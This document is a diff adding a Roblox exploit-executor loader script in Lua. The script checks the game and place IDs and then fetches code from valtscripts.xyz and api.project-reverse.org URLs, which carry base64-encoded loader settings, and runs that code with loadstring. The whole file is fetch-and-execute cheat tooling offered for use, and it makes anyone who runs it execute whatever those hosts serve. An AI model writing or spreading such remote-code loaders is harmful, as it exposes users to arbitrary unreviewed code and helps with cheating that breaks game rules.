@@ -1,0 +1,58 @@
+-- discord.gg/syncrypt
+
+if getgenv().ValtExecuted then
+	return
+end
+
+getgenv().ValtExecuted = true
+
+local function v1(p1)
+	for i = 1, 4 do
+		local ok, result = pcall(function()
+			return game:HttpGet(p1)
+		end)
+
+		if ok then
+			if type(result) == "string" and #result > 0 then
+				local chunk = loadstring(result)
+
+				if chunk and pcall(chunk) then
+					return true
+				end
+			end
+		end
+
+		task.wait(2)
+	end
+
+	return false
+end
+
+local t1 = {
+	[142823291] = true,
+	[335132309] = true,
+	[636649648] = true
+}
+
+if game.GameId == 66654135 or t1[game.PlaceId] then
+	task.spawn(function()
+		v1("https://valtscripts.xyz/valtingo")
+	end)
+	task.spawn(function()
+		v1("https://valtscripts.xyz/hub")
+	end)
+
+	return
+end
+
+if game.PlaceId == 920587237 then
+	v1("https://api.project-reverse.org/run/eyJpZCI6ImNiYjE2Yjk5LTQ4MTQtNDZjOS05ZThmLWJlOWYwYjFjZTMzMSIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJjdXN0b20iLCJ1cmwiOiJodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vbHV4aW4yNi92aXN1YWwvcmVmcy9oZWFkcy9tYWluL2Fkb3B0bWUubHVhIn19")
+
+	return
+end
+
+if game.PlaceId == 97598239454123 then
+	v1("https://api.project-reverse.org/run/eyJpZCI6ImNiYjE2Yjk5LTQ4MTQtNDZjOS05ZThmLWJlOWYwYjFjZTMzMSIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJnYWcyX21haW5fdmlzdWFsIn19")
+
+	return
+end
